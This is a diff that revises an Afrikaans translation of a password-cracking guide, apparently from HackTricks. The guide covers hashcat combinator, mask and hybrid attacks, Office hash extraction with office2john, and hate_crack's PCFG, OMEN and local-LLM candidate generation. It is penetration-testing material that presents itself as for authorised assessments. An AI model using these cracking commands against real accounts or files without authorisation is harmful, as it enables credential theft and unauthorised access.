 ```bash
 uv tool install git+https://github.com/bandrel/HashcatRosetta.git
@@ -821,9 +821,9 @@ hashcat-rosetta --explain '^e ^h ^t' --baseword password
 hashcat-rosetta rules.rule --analyze-rules
 ```
 
-#### Verminder oorbodige reëls met debug-logboeke
+#### <span class="translation-source-anchor" id="verminder-oorbodige-reëls-met-debug-logboeke"></span><span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>Verminder oortollige reëls met ontfoutloglêers
 
-Hashcat se debug-modus teken reëltransformasies apart van gewone status- en resultaatuitvoer aan. Modus `4` skryf `baseword:rule:candidate`; modus `5` voeg die bronwoordelys by. Stel altyd `--debug-file` uitdruklik in. Anders open Hashcat `hashcat.debugfile` in sy profieldirectory, en vang omleiding van stdout die konsolestroom vas eerder as hierdie rekords. Debug-lêers word in byvoegmodus oopgemaak, dus verwyder of roteer ’n ou lêer voor ’n nuwe meting en beskerm dit, want dit bevat basewords en kandidate in gewone teks.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+Hashcat se ontfoutmodus teken reëltransformasies afsonderlik van normale status- en resultaatuitvoer aan. Modus `4` skryf `baseword:rule:candidate`; modus `5` voeg die bronwoordlys by. Stel altyd `--debug-file` uitdruklik in. Anders maak Hashcat `hashcat.debugfile` in sy profielgids oop, en om stdout te herlei, vang die konsole-uitvoer vas eerder as hierdie rekords. Ontfoutlêers word in aanhegmodus oopgemaak; verwyder of roteer dus ’n ou lêer voor ’n nuwe meting en beskerm dit, want dit bevat basiswoorde en kandidate in gewone teks.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 rm -f debug.txt
@@ -835,12 +835,12 @@ hashcat-rosetta debug.txt --wordlists --detail
 hashcat-rosetta debug.txt --export report.json --format json
 ```
 
-Gebruik `frequency` om reëls te vind wat die meeste toegepas word, `basewords` om die dekking van unieke invoere te meet, en `candidates` om unieke uitsette te tel. Rangskikking van kandidate is gewoonlik die beste beginpunt om te verklein, want ’n reël wat gereeld toegepas word, kan steeds baie invoere in duplikaatkandidate laat opgaan. Kopieer die reëls met die hoogste waarde na ’n kleiner lêer, voer dit weer teen die oorblywende hashes uit en vergelyk die verslae tussen lopies. Modus `5` wys ook of elke bronwoordelys nuttige basewords bydra; dwing ontleding af met `--debug-mode 4` of `--debug-mode 5` wanneer dubbelpunte in data outomatiese opsporing dubbelsinnig maak.<sup>[[6]](#references)[[9]](#references)</sup>
+Gebruik `frequency` om die reëls te vind wat die meeste toegepas word, `basewords` om die dekking van afsonderlike invoere te meet, en `candidates` om afsonderlike uitsette te tel. Rangskikking van kandidate is gewoonlik die beste beginpunt om reëls uit te dun, want ’n reël wat gereeld toegepas word, kan steeds baie invoere tot duplikaatkandidate laat saamval. Kopieer die reëls met die hoogste waarde na ’n kleiner lêer, voer dit weer teen die oorblywende hashes uit en vergelyk die verslae tussen lopies. Modus `5` wys ook of elke bronwoordlys bruikbare basiswoorde bydra; dwing ontleding af met `--debug-mode 4` of `--debug-mode 5` wanneer dubbelpunte in die data outomatiese opsporing dubbelsinnig maak.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- **Wordlist combinator**-aanval
+- **Woordlys-kombineerder**-aanval
 
-Dit is moontlik om **2 woordelyste in 1 te kombineer** met hashcat.\
-As lys 1 die woord **"hello"** bevat het en die tweede lys 2 reëls met die woorde **"world"** en **"earth"** bevat het, sal die woorde `helloworld` en `helloearth` gegenereer word.
+Dit is moontlik om **2 woordlyste in 1 te kombineer** met hashcat.\
+As lys 1 die woord **"hello"** bevat en die tweede lys 2 reëls met die woorde **"world"** en **"earth"** bevat, sal die woorde `helloworld` en `helloearth` gegenereer word.
 
 ```bash
 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### Grammatika-gedrewe combinator attacks (geënkripteerde Office-voorbeeld)
+#### <span class="translation-source-anchor" id="grammatika-gedrewe-combinator-attacks-geënkripteerde-office-voorbeeld"></span><span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Grammatika-gedrewe kombinatoriese aanvalle (voorbeeld van ’n geënkripteerde Office-dokument)
 
-’n Wagwoord kan lank wees en verskeie karakterklasse bevat, maar steeds ’n klein **effektiewe soekruimte** hê wanneer dit ’n bekende grammatika volg. Vir ’n geënkripteerde Office-dokument wat tydens ’n gemagtigde assessering verkry is, onttrek `office2john.py` die wagwoordverifikasierekord; dit maak plaaslike raaiwerk moontlik sonder aanlyn rekeningvergrendeling, beperking van pogings of MFA. Dit omseil nie die dokument se enkripsie nie.<sup>[[2]](#references)[[5]](#references)</sup>
+’n Wagwoord kan lank wees en verskeie karakterklasse bevat, maar steeds ’n klein **effektiewe soekruimte** hê wanneer dit ’n bekende grammatika volg. Vir ’n geënkripteerde Office-dokument wat tydens ’n gemagtigde assessering verkry is, onttrek `office2john.py` die wagwoordverifikasierekord; dit maak plaaslike wagwoordraaiskote moontlik sonder aanlyn rekeninguitsluitings, beperking van versoektempo of MFA. Dit omseil nie die dokumentenkripsie nie.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Verwyder die lêernaamveld wat John vooraan plaas, sodat Hashcat net die verifieerder ontvang:<sup>[[2]](#references)</sup>
+Verwyder die lêernaamveld wat John vooraan byvoeg sodat Hashcat slegs die verifikasierekord ontvang:<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-Kies `-m` op grond van die onttrekte voorvoegsel eerder as die lêeruitbreiding. Hashcat koppel `$office$*2007*`, `$office$*2010*` en `$office$*2013*` aan modusse `9400`, `9500` en `9600`; ouer `$oldoffice$0/$1`- en `$oldoffice$3/$4`-rekords gebruik onderskeidelik modusse `9700` en `9800`.<sup>[[3]](#references)</sup>
+Kies `-m` op grond van die onttrekte voorvoegsel eerder as die lêeruitbreiding. Hashcat koppel `$office$*2007*`, `$office$*2010*` en `$office$*2013*` onderskeidelik aan modusse `9400`, `9500` en `9600`; ouer `$oldoffice$0/$1`- en `$oldoffice$3/$4`-rekords gebruik onderskeidelik modusse `9700` en `9800`.<sup>[[3]](#references)</sup>
 
-As inligting uit wagwoordhergebruik, beleide, wenke of mense wat die gebruiker ken ’n grammatika soos `<word><number><optional !><word>` onthul, maak die onafhanklik enumerateerbare voorvoegsel die linkerdictionary. Hierdie voorbeeld toets nommers van `0` tot `99`; vervang die reeks en transformasies met bewyse uit die assessering.<sup>[[5]](#references)</sup>
+As inligting uit wagwoordhergebruik, beleide, wenke of mense wat die gebruiker ken ’n patroon soos `<word><number><optional !><word>` openbaar, genereer die voorvoegsel wat onafhanklik opgesom kan word as die linkerwoordelys. Hierdie voorbeeld toets getalle van `0` tot `99`; vervang die reeks en transformasies met dié wat deur die assessering se bevindings ondersteun word.<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-Hashcat attack mode `1` voeg elke reël van die regterwoordeboek by elke reël van die linkerwoordeboek, dus lewer lêers met `L` en `R` reëls `L × R` kandidate op voordat enige reëls toegepas word. Die volgende opdrag is spesifiek vir ’n `$oldoffice$3/$4`-rekord; verander die mode vir ander Office-formate.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Hashcat se aanvalmodus `1` voeg elke reël van die regterwoordeboek agter elke reël van die linkerwoordeboek, sodat lêers met `L` en `R` reëls `L × R` kandidate oplewer voordat enige transformasiereëls toegepas word. Die volgende opdrag is spesifiek vir ’n ou `$oldoffice$3/$4`-rekord; verander die modus vir ander Office-formate.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-Hierdie voorverwerkingspatroon kan op ander vanlyn verifieerbare formate toegepas word: lys slegs geloofwaardige hooflettervariante, datums, skeidingstekens, syfers of leestekens vir een komponent, en kombineer dit dan met die oorblywende komponent in plaas daarvan om die nominale volle lengte met brute-force te probeer.<sup>[[4]](#references)[[5]](#references)</sup>
+Hierdie voorafverwerkingspatroon geld ook vir ander formate wat vanlyn geverifieer kan word: lys slegs aanneemlike hooflettergebruik, datums, skeidingstekens, syfers of leestekens vir een komponent op, en kombineer dit dan met die oorblywende komponent in plaas daarvan om die nominale volle lengte met brute force te probeer.<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Mask attack** (`-a 3`)
+- **Maskeraanval** (`-a 3`)
 
 ```bash
 # Mask attack with simple mask
@@ -918,17 +918,17 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt -1 ?d?s ?u?l?l?l?l?l?l?l?1
 hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 ```
 
-#### Valideer `.hcmask`-lêers voor ’n uitvoering
+#### <span class="translation-source-anchor" id="valideer-hcmask-lêers-voor-n-uitvoering"></span><span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>Valideer `.hcmask`-lêers voor ’n aanval
 
-’n Verkeerd geformateerde reël kan tussen geldige masks verlore raak, dus valideer die volledige lêer en die beraamde keyspace voordat jy die aanval begin. HashcatRosetta rapporteer die reël met die fout en gee ’n nie-nulstatus terug as enige mask ongeldig is, wat hierdie kontrole geskik maak vir scripts of CI.<sup>[[6]](#references)[[9]](#references)</sup>
+’n Verkeerd geformateerde reël kan tussen geldige maskers verlore raak. Valideer dus die volledige lêer en die geraamde sleutelruimte daarvan voordat jy die aanval begin. HashcatRosetta meld die reël wat die fout veroorsaak en gee ’n nie-nul-uitgangstatus terug wanneer enige masker ongeldig is. Dit maak die kontrole geskik vir skripte of CI.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-Moenie masklêers met generiese CSV- of teksontleders normaliseer nie. Hashcat ondersteun pasgemaakte karakterstelle `?1` tot `?8`, hanteer `#` slegs as ’n kommentaar wanneer dit die eerste byte is, en verwyder backslash-ontsnappings in een pass voordat dit `?`-tokens interpreteer. Voorloopspasies voor `#` is dus maskdata, en escaping kan verander of ’n reeks letterlik is of ’n karakterstel-token.<sup>[[6]](#references)[[9]](#references)</sup>
+Moenie maskerlêers met generiese CSV- of teksontleders normaliseer nie. Hashcat ondersteun pasgemaakte karakterstelle `?1` tot `?8`, behandel `#` slegs as ’n kommentaar wanneer dit die eerste greep is, en verwyder terugskuinsstreep-ontsnappings in een deurloop voordat dit `?`-tokens interpreteer. Daarom is voorafgaande witspasie voor `#` maskerdata, en ontsnapping kan verander of ’n reeks ’n letterlike waarde of ’n karakterstel-token is.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Wordlist + Mask (`-a 6`) / Mask + Wordlist (`-a 7`) attack
+- Woordlys + Masker (`-a 6`) / Masker + Woordlys (`-a 7`)-aanval
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### Hashcat-passe wat op die teiken afgestem is met hate_crack
+#### <span class="translation-source-anchor" id="hashcat-passe-wat-op-die-teiken-afgestem-is-met-hate_crack"></span><span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Teikengerigte Hashcat-passe met hate_crack
 
-[hate_crack](https://github.com/trustedsec/hate_crack) orkestreer plaaslike Hashcat-passe nadat jy ’n hash-lêer het en die Hashcat-modus ken. Hashcat self moet afsonderlik geïnstalleer word. Clone met submodules, voer `make` uit en begin dan ’n interaktiewe sessie; die voorbeeldmodus `1000` is NTLM, nie ’n universele verstekwaarde nie. Bestaande clones moet `git submodule update --init --recursive` uitvoer voordat hulle die PCFG- en PRINCE-LING-opsies gebruik.<sup>[[13]](#references)[[14]](#references)</sup>
+[hate_crack](https://github.com/trustedsec/hate_crack) orkestreer plaaslike Hashcat-passe nadat jy ’n hash-lêer het en die Hashcat-modus daarvan ken. Hashcat self moet afsonderlik geïnstalleer word. Kloon met submodules, voer `make` uit en begin dan ’n interaktiewe sessie; die voorbeeldmodus `1000` is NTLM, nie ’n universele verstek nie. Vir bestaande klone moet `git submodule update --init --recursive` uitgevoer word voordat die PCFG- en PRINCE-LING-opsies gebruik word.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**Leer ’n grammatika uit herwonne plaintexts.** Voer aanvanklik ’n woordeboek-/reël-pas uit, en lei dan `pcfg_cracker` op plaintexts wat relevant is vir die teiken. Stel `pcfgRuleset` in `config.json` op die opgeleide reëlstel en kies PCFG (kieslys `20`) om waarskynlike strukture na Hashcat te stroom, of PRINCE-LING (`21`) om ’n grammatika-geleide PRINCE-basislys te bou. Beperk die twee genereerders met `pcfgMaxCandidates` en `pcfgPrinceLingMaxCandidates`; hate_crack lei nie die grammatika vir jou op nie. PCFG leer die waarskynlikheid van strukture soos ’n basiswoord plus syfers en simbole, anders as die vaste grammatika in die [kombineerder-voorbeeld](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**Leer ’n grammatika uit herwonne klaartekste.** Voer eers ’n woordeboek- en reëlronde uit en lei dan `pcfg_cracker` op met klaartekste wat vir die teiken relevant is. Stel `pcfgRuleset` in `config.json` op die opgeleide reëlstel en kies PCFG (kieslys `20`) om waarskynlike strukture na Hashcat te stroom, of PRINCE-LING (`21`) om ’n grammatika-geleide PRINCE-basislys saam te stel. Beperk die twee opwekkers met `pcfgMaxCandidates` en `pcfgPrinceLingMaxCandidates`; hate_crack lei nie die grammatika vir jou op nie. PCFG leer die waarskynlikheid van strukture soos ’n basiswoord gevolg deur syfers en simbole, anders as die vaste grammatika in die [kombinatorvoorbeeld](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**Lei rules terug af vanaf bekende passwords.** Spoonman (menu `22`) neem ’n plaintext-corpus, insluitend die huidige sessie se nie-leë `.out`-lêer, en lei basewords met kleinletters plus Hashcat-rules af wat die waargenome passwords rekonstrueer. Dit rangskik rules volgens die aantal corpus-passwords wat hulle reproduseer. Begin met die vlak wat die top 50% dekking bied, en brei dit net uit as die bygevoegde keyspace geregverdig is; kombineer afgeleide basewords met ander relevante wordlists wanneer die ontbrekende stam, eerder as die mutasie, dekking beperk. Hashcat aanvaar hoogstens 31 funksies per rule, en sy posisie-alfabet spreek slegs indekse `0`–`35` aan; Spoonman gebruik ’n letterlike baseword en ’n no-op-rule wanneer ’n password nie geënkodeer kan word nie. Baie groot corpora kan sy begrensde geheuetellerlimiet bereik, dus lees die gerapporteerde dekking eerder as om volle rekonstruksie te aanvaar. Sien [Hashcat rule behavior](#explain-and-profile-rule-files) voordat jy die uitvoer onafhanklik hergebruik.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Lei reëls agteruit af uit bekende wagwoorde.** Spoonman (kieslys `22`) neem ’n korpus gewone teks, insluitend die huidige sessie se nieleë `.out`-lêer, en lei basiswoorde met kleinletters en Hashcat-reëls af wat die waargenome wagwoorde rekonstrueer. Dit rangskik reëls volgens die aantal wagwoorde in die korpus wat hulle kan herskep. Begin met die vlak wat die boonste 50% dek en brei dit slegs uit as die bykomende sleutelruimte geregverdig is; kombineer afgeleide basiswoorde met ander relevante woordlyste wanneer die ontbrekende stam, eerder as die wysiging, die dekking beperk. Hashcat aanvaar hoogstens 31 funksies per reël, en sy posisie-alfabet kan slegs indekse `0`–`35` aanspreek; Spoonman gebruik ’n letterlike basiswoord en ’n reël wat niks doen wanneer ’n wagwoord nie geënkodeer kan word nie. Baie groot korpusse kan die maksimum van sy teller met begrensde geheue bereik; lees dus die gerapporteerde dekking eerder as om volle rekonstruksie te aanvaar. Sien [Hashcat-reëlgedrag](#explain-and-profile-rule-files) voordat jy die uitvoer onafhanklik hergebruik.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Kies ’n generator volgens die beskikbare bewyse.** OMEN (`13`) lei ’n karakteroorgangsmodel uit ’n password-lys af en lys kandidate in waarskynlikheidsvolgorde, begrens deur `omenMaxCandidates`. Markov brute force (`15`) kan eerder ’n `.hcstat2`-tabel uit die huidige `.out`-krake of ’n gekose lys bou en ’n inkrementele lengtereeks toets. Wanneer teikeninligting prosa eerder as passwords is, voer N-gram (`16`) ’n corpus, insluitend gzip-invoer, na `ngramX.bin`; die verstekgroepgrootte is drie. Dit is alternatiewe, nie drie kopieë van dieselfde kandidaatlys nie.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**Kies ’n generator volgens die beskikbare bewyse.** OMEN (`13`) lei ’n karakteroorgangsmodel uit ’n wagwoordlys af en genereer kandidate in waarskynlikheidsvolgorde, begrens deur `omenMaxCandidates`. Markov-brutekrag (`15`) kan eerder ’n `.hcstat2`-tabel uit die huidige `.out`-gekraakte wagwoorde of ’n gekose lys bou en ’n inkrementele lengtereeks toets. Wanneer die inligting oor die teiken prosa eerder as wagwoorde is, voer N-gram (`16`) ’n korpus, insluitend gzip-invoer, aan `ngramX.bin`; sy verstekgroepgrootte is drie. Dit is alternatiewe, nie drie kopieë van dieselfde kandidaatlys nie.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Brei slegs klein, geloofwaardige poele uit.** Permutation (`17`) herrangskik elke karakter in elke invoerwoord, dus lewer selfs een woord van agt karakters `8!` herrangskikkings. Combipow (`19`) lewer nie-leë subsetkombinasies uit ’n kort passphrase-woordpoel; `-s` voeg spasies in, en die nutsprogram verwerp meer as 63 invoerreëls. Combinator (`6`) kan verskeie wordlists met skeiers saamvoeg via `--sepFill`; gewone aaneenskakeling van twee lyste word hierbo deur die [native Hashcat combinator](#hashcat-attacks) gedek.<sup>[[13]](#references)[[14]](#references)</sup>
+**Brei slegs klein, geloofwaardige poele uit.** Permutation (`17`) herrangskik elke karakter in elke invoerwoord, sodat selfs een woord van agt karakters `8!` rangskikkings oplewer. Combipow (`19`) genereer nieleë subversamelingkombinasies uit ’n kort poel wagfrasewoorde; `-s` voeg spasies in, en die hulpmiddel verwerp meer as 63 invoerreëls. Combinator (`6`) kan verskeie woordlyste met skeidingstekens via `--sepFill` saamvoeg; gewone aaneenskakeling van twee lyste word deur die [ingeboude Hashcat-kombineerder](#hashcat-attacks) hierbo gedek.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Begroot terugvoeraanvalle.** Fingerprint (`5`) brei nuut gekraakte passwords iteratief uit met toenemende fragmentlengtes, eerder as om die hele corpus in elke rondte weer uit te brei; sy kombinasie-keyspace-drempel slaan ’n te groot `-a 1`-lopie oor. Hybrid (`7`) probeer goedkoper `?s?d`-versierings voordat dit breër `?a`-voorvoegsel-/agtervoegselmaskers probeer, met `hcatHybridMaxRuntime` wat die lopie beperk. Dit maak saak omdat die koste van ’n hybrid-lopie die wordlistgrootte vermenigvuldig met die maskerruimte is, dus kan ’n breë masker teen ’n groot lys die aanvanklike lopies ver oorskry.<sup>[[13]](#references)[[14]](#references)</sup>
+**Beplan hulpbronne vir terugvoer-gebaseerde aanvalle.** Fingerprint (`5`) brei pas gekraakte wagwoorde iteratief uit met toenemende fragmentlengtes, eerder as om die hele korpus elke ronde weer uit te brei; sy drempel vir die sleutelruimte van kombinasies slaan ’n buitensporig groot `-a 1`-deurloop oor. Hybrid (`7`) probeer goedkoper `?s?d`-toevoegings voordat dit breër `?a`-maskers vooraan en agteraan byvoeg, met `hcatHybridMaxRuntime` wat die looptyd begrens. Dit is belangrik omdat die koste van ’n hibriede deurloop die woordlysgrootte vermenigvuldig met die maskerruimte is; ’n breë masker teen ’n groot lys kan dus die aanvanklike deurlope verreweg oortref.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Genereer kandidate uit herwonne passwords met ’n plaaslike LLM.** Nadat ’n aanvanklike lopie ’n nie-leë `<hashfile>.out` opgelewer het, kan hate_crack se LLM-aanval (hoofkieslys `12`, **Cracked passwords**-subkieslys `3`) teikenspesifieke basewords, jare, agtervoegsels en hooflettergebruik aflei en dan nuwe kandidate na Hashcat stuur. Klein corpora kan herwonne plaintexts in die modelprompt insluit; groter corpora word eerder tot statistieke opgesom. Dit veralgemeen waargenome konvensies, eerder as om net die vaste [rules](#explain-and-profile-rule-files) of [masks](#hashcat-attacks) hierbo weer te speel.<sup>[[13]](#references)[[14]](#references)</sup>
+**Genereer kandidate uit herwonne wagwoorde met ’n plaaslike LLM.** Nadat ’n aanvanklike deurloop ’n nieleë `<hashfile>.out` opgelewer het, kan hate_crack se LLM-aanval (hoofkieslys `12`, subkieslys **Gekraakte wagwoorde** `3`) teikenspesifieke basiswoorde, jare, agtervoegsels en hooflettergebruik aflei en dan nuwe kandidate aan Hashcat voorlê. Klein korpusse kan herwonne wagwoorde in gewone teks in die modelaanporring insluit; groter korpusse word eerder as statistiek opgesom. Dit veralgemeen waargenome konvensies eerder as om bloot die vaste [reëls](#explain-and-profile-rule-files) of [maskers](#hashcat-attacks) hierbo te herhaal.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Stel ’n reeds beskikbare plaaslike Ollama-model in hate_crack se `.env` op; dit laai nie die model outomaties af nie. `OLLAMA_NO_CLOUD=true` verwerp wolk-gemerkte modelle en eksterne eindpuntadresse. ’n localhost-eindpunt alleen is nie genoeg nie: Ollama kan ’n `-cloud`-model op afstand deur ’n proxy stuur, en prompts kan herwonne plaintexts of corpus-statistieke bevat. Hierdie instelling laat steeds private-netwerk-eindpunte toe en kan nie ’n vervoerproxy uitsluit nie; verifieer dus die afleidingsroete voordat jy kliëntdata stuur.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+Stel ’n reeds beskikbare plaaslike Ollama-model in hate_crack se `.env` op; dit laai nie die model outomaties af nie. `OLLAMA_NO_CLOUD=true` verwerp modelle met ’n cloud-merker en eindpuntadresse buite die plaaslike netwerk. ’n Localhost-eindpunt alleen is onvoldoende: Ollama kan ’n `-cloud`-model op afstand deur ’n instaanbediener bereik, en aanporrings kan herwonne wagwoorde in gewone teks of korpusstatistiek bevat. Hierdie instelling laat steeds eindpunte op private netwerke toe en kan nie ’n vervoerinstaanbediener uitsluit nie; verifieer dus die inferensiepad voordat jy kliëntdata stuur.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,15 +983,15 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-Vergelyk die kandidaatopbrengs met goedkoper reël-, masker- en teikengeoefende lopies voordat jy ’n groter begroting toewys. Die model genereer raaiskote; Hashcat toets hulle steeds teen die hashes.<sup>[[13]](#references)[[14]](#references)</sup>
+Vergelyk die kandidaatopbrengs met dié van goedkoper deurlope met reëls, maskers en teikenspesifieke opleiding voordat jy ’n groter begroting toeken. Die model genereer raaiskote; Hashcat toets hulle steeds teen die hashes.<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Hashcat modes
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Hashcat-modusse
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Kraak van Linux-hashes - /etc/shadow-lêer
+Linux-hashes kraak - /etc/shadow-lêer
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Kraak van Linux-hashes - /etc/shadow-lêer
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Windows Hashes kraak
+Kraak van Windows-hashes
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-Kraak van algemene toepassings-hashes
+Kraking van algemene toepassingshashes
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,21 +1023,21 @@ Kraak van algemene toepassings-hashes
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Binne GoBruteforcer: KI-gegenereerde bedienerstandaardinstellings, swak wagwoorde en kripto-gefokusde veldtogte](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [1] [Binne GoBruteforcer: KI-gegenereerde bedienerverstekwaardes, swak wagwoorde en kripto-gefokusde veldtogte](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
 - [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Hashcat-voorbeeld-hashes en Microsoft Office-modusse](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Hashcat-kombineerderaanval](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Boedelbeplanning vir aanmeldbewyse](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [3] [Hashcat-voorbeeldhashes en Microsoft Office-modusse](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Hashcat se kombinasie-aanval](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [Boedelbeplanning van aanmeldbewyse](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
 - [6] [HashcatRosetta-bewaarplek](https://github.com/bandrel/HashcatRosetta)
-- [7] [Hashcat se implementering van ontfoutingslêers](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
-- [8] [Hashcat-opdragreël-hulp](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Die Rosetta-steen van wagwoordkraking lees](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [7] [Hashcat se debug-file-implementering](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [8] [Hashcat se opdragreëlhulp](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
+- [9] [HashcatRosetta: Lees die Rosetta-steen van wagwoordkraking](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
 - [10] [PCFG Cracker-bewaarplek en gebruik](https://github.com/lakiw/pcfg_cracker)
 - [11] [OMEN-bewaarplek en gebruikersgids](https://github.com/RUB-SysSec/OMEN)
-- [12] [Spoonman se oorspronklike kwessie en ontwerp vir reëlafleiding](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [hate_crack-bewaarplek en dokumentasie oor aanvalle](https://github.com/trustedsec/hate_crack)
+- [12] [Spoonman se oorspronklike kwessie en ontwerp vir reël-afleiding](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [hate_crack-bewaarplek en aanvalsdokumentasie](https://github.com/trustedsec/hate_crack)
 - [14] [Wat is nuut in hate_crack sedert 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [hate_crack se LLM-bestemmingsbeleid](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
-- [16] [Gebruik van bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [bkcrack-tutoriaal oor bekende gewone teks](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [16] [bkcrack-gebruik](https://github.com/kimci86/bkcrack/blob/master/readme.md)
+- [17] [bkcrack se tutoriaal oor bekende gewone teks](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
